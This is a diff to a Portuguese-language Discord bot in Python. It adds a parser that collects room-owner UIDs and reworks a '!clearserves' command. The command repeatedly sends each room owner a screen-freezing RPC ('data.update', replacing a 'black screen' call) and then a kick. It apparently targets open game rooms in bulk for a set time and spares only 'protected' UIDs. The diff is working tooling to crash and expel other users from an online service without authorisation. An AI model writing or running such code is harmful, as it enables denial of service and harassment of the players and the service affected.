@@ -765,6 +765,41 @@ async def stop(ctx, uid: str):
     await ctx.send(f"🛑 Parado → **{nome}**")
 
 
+def extrair_donos(data):
+    """Varre qualquer formato do /todas e devolve os UIDs dos donos das salas."""
+    achados = []
+
+    def visitar(obj):
+        if isinstance(obj, dict):
+            # dono pode vir como uin, owner, owner_uin, room_uin, host_uin
+            dono = None
+            for chave in ("uin", "owner", "owner_uin", "ownerUin", "room_uin",
+                          "roomUin", "host_uin", "hostUin", "hostUid", "uid"):
+                v = obj.get(chave)
+                if isinstance(v, (int, str)) and str(v).isdigit() and len(str(v)) >= 6:
+                    dono = str(v)
+                    break
+            if dono:
+                achados.append(dono)
+            for v in obj.values():
+                if isinstance(v, (dict, list)):
+                    visitar(v)
+        elif isinstance(obj, list):
+            for v in obj:
+                visitar(v)
+
+    visitar(data)
+    # normaliza e remove repetidos mantendo a ordem
+    out = []
+    for u in achados:
+        try:
+            u = normalizar_uid(u)
+        except ValueError:
+            continue
+        if u not in out:
+            out.append(u)
+    return out
+
 # ===================== CLEARSERVES =====================
 @bot.command(name="clearserves", help="Expulsa todos os donos de sala abertas, incluindo cloud. Ex: !clearserves 60s 500")
 async def clearserves(ctx, duracao: str = "30s", intervalo: int = 600):
@@ -787,17 +822,16 @@ async def _clearserves_loop(ctx, duracao_s, intervalo_ms):
     try:
         while time.monotonic() - inicio < duracao_s:
             data, _ = get_worker("/todas", timeout=25)
-            lista = (data or {}).get("list") or []
-            uids = [str(x["uin"]) for x in lista if isinstance(x, dict) and x.get("uin")]
+            uids = extrair_donos(data)
 
-            for uid in uids[:50]:
+            for uid in uids[:60]:
                 if time.monotonic() - inicio >= duracao_s:
                     break
                 if is_protegido(uid):
                     ignorados += 1
                     continue
-                # tela preta primeiro: deixa o host sem resposta
-                get_worker("/rpc/rota", {"rota": "data.capture", "alvo": uid, "corpo": 0}, timeout=20)
+                # data.update trava a tela; depois o kick derruba
+                get_worker("/rpc/rota", {"rota": "data.update", "alvo": uid, "corpo": 0}, timeout=20)
                 d, _ = get_worker("/rpc/kick", {"alvo": uid}, timeout=25)
                 if d is None:
                     falhas += 1
